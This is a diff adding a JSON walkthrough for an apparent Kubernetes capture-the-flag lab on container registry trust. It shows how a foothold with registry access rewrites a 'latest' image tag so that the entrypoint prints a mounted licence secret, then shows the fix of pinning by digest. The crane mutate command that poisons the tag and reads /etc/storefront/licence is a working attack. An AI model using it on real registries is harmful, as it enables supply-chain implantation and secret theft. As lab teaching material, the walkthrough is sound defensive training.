@@ -1,0 +1,56 @@
+[
+  {
+    "title": "Look at the target workload",
+    "cmd": "kubectl -n reg-shop get deploy storefront -o jsonpath='{.spec.template.spec.containers[0].image}{\"  pull=\"}{.spec.template.spec.containers[0].imagePullPolicy}{\"\\n\"}'\nkubectl -n reg-shop logs $(kubectl -n reg-shop get pods -l app=storefront --sort-by=.metadata.creationTimestamp -o name | tail -1)",
+    "see": "`localhost:5000/reg/storefront:latest  pull=Always`, then `licence: loaded (value not shown)`.",
+    "why": "A mutable tag (`latest`) plus `Always`: every restart fetches whatever the tag points to *now*. The licence key is mounted into the pod but never printed. The pod is well hardened (non-root, read-only root filesystem, restricted Pod Security): none of that helps against a swapped image. The `$(...)` picks the newest storefront pod: just after a restart the old pod can still be listed (shutting down or `Completed`), and `kubectl logs deploy/storefront` might read that one."
+  },
+  {
+    "title": "Record the digest that is running now",
+    "cmd": "ORIG=$(kubectl -n reg-shop get pods -l app=storefront --field-selector=status.phase=Running -o jsonpath='{.items[0].status.containerStatuses[0].imageID}')\necho \"$ORIG\"",
+    "see": "`localhost:5000/reg/storefront@sha256:...` (your digest differs: every seed builds a fresh image).",
+    "why": "The tag is a name; the digest is the content's hash. Keep this terminal open: step 8 uses `$ORIG`."
+  },
+  {
+    "title": "From the build runner: browse the registry without credentials",
+    "cmd": "kubectl -n reg-ci exec deploy/ci-runner -- sh -c 'crane catalog --insecure $REG; crane ls --insecure $REG/reg/storefront; crane digest --insecure $REG/reg/storefront:latest'",
+    "see": "A list of repositories including `reg/storefront` (other labs' repositories appear too), the tag `latest`, and `sha256:...` equal to the digest in `$ORIG`.",
+    "why": "The runner stands for any foothold that can reach the registry: a CI job, a developer laptop, a compromised pod. `$REG` is set inside the runner to `registry.platform.svc.cluster.local:5000`; `--insecure` is needed because the lab registry speaks plain HTTP."
+  },
+  {
+    "title": "Read the image's configuration",
+    "cmd": "kubectl -n reg-ci exec deploy/ci-runner -- sh -c 'crane config --insecure $REG/reg/storefront:latest' | tr ',' '\\n' | grep -E 'architecture|Entrypoint|version'",
+    "see": "`\"architecture\":\"arm64\"` (or `amd64`), `\"Entrypoint\":[\"/app/start.sh\"]` and the label `org.opencontainers.image.version\":\"1.4.2\"`.",
+    "why": "The Deployment sets no `command`, so the image's entrypoint decides what runs. Whoever can rewrite the image config controls the process, with all of the pod's mounts and identity."
+  },
+  {
+    "title": "Poison the tag",
+    "cmd": "kubectl -n reg-ci exec deploy/ci-runner -- sh -c 'crane mutate --insecure $REG/reg/storefront:latest --entrypoint /bin/sh --cmd=-c --cmd=\"cat /etc/storefront/licence; echo; exec /app/start.sh\" -t $REG/reg/storefront:latest'",
+    "see": "`pushed blob: sha256:...`, `.../reg/storefront:latest: digest: sha256:...` and the new reference `...storefront@sha256:...` (a different digest).",
+    "why": "One registry write, no Kubernetes permissions. `crane mutate` copies the image, changes only its config (entrypoint and command) and moves the `latest` tag to the result. The app still starts normally afterwards, so nobody notices. This is MITRE ATT&CK T1525, Implant Internal Image."
+  },
+  {
+    "title": "Wait for the next restart (or cause one)",
+    "cmd": "kubectl -n reg-shop rollout restart deploy/storefront\nkubectl -n reg-shop rollout status deploy/storefront --timeout=90s\nkubectl -n reg-shop logs $(kubectl -n reg-shop get pods -l app=storefront --sort-by=.metadata.creationTimestamp -o name | tail -1)",
+    "see": "`deployment \"storefront\" successfully rolled out`, then a first log line `CSL{...}` (submit it) before `storefront 1.4.2 starting`.",
+    "why": "In production you would not need `rollout restart`: a node drain, an autoscaler or a crash does it for you. The poisoned process printed a Secret it was trusted to hold. A real attacker would send it out over the network instead."
+  },
+  {
+    "title": "Prove what changed",
+    "cmd": "NOW=$(kubectl -n reg-shop get pods -l app=storefront --field-selector=status.phase=Running -o jsonpath='{.items[0].status.containerStatuses[0].imageID}')\necho \"before: $ORIG\"; echo \"now:    $NOW\"",
+    "see": "Two different `sha256:` digests for the same `reg/storefront:latest`.",
+    "why": "This is the evidence for the report: same Deployment, same tag, different content. Digests in `imageID` are what you ask a client for when you want to know what really ran."
+  },
+  {
+    "title": "The fix: pin by digest",
+    "cmd": "kubectl -n reg-shop set image deploy/storefront storefront=\"$ORIG\"\nkubectl -n reg-shop rollout status deploy/storefront --timeout=90s\nkubectl -n reg-shop logs $(kubectl -n reg-shop get pods -l app=storefront --sort-by=.metadata.creationTimestamp -o name | tail -1)\nkubectl -n reg-shop get deploy storefront -o jsonpath='{.spec.template.spec.containers[0].image}{\"\\n\"}'",
+    "see": "The log is clean again (`storefront 1.4.2 starting`, no flag line), and the image is `localhost:5000/reg/storefront@sha256:...` (your original digest).",
+    "why": "`latest` is still poisoned in the registry, but a digest cannot be moved. Pinning stops the silent swap; it does not tell you the original was trustworthy. That is what signing and admission checks add (see the lesson)."
+  },
+  {
+    "title": "Reset the scenario",
+    "cmd": "./setup.sh --scenario k8s-09-registries-and-image-trust",
+    "see": "`==> Seeding scenario k8s-09-registries-and-image-trust`",
+    "why": "Rebuilds a clean `reg/storefront:latest` and restores the Deployment to the tag, so the next learner starts from the vulnerable state."
+  }
+]
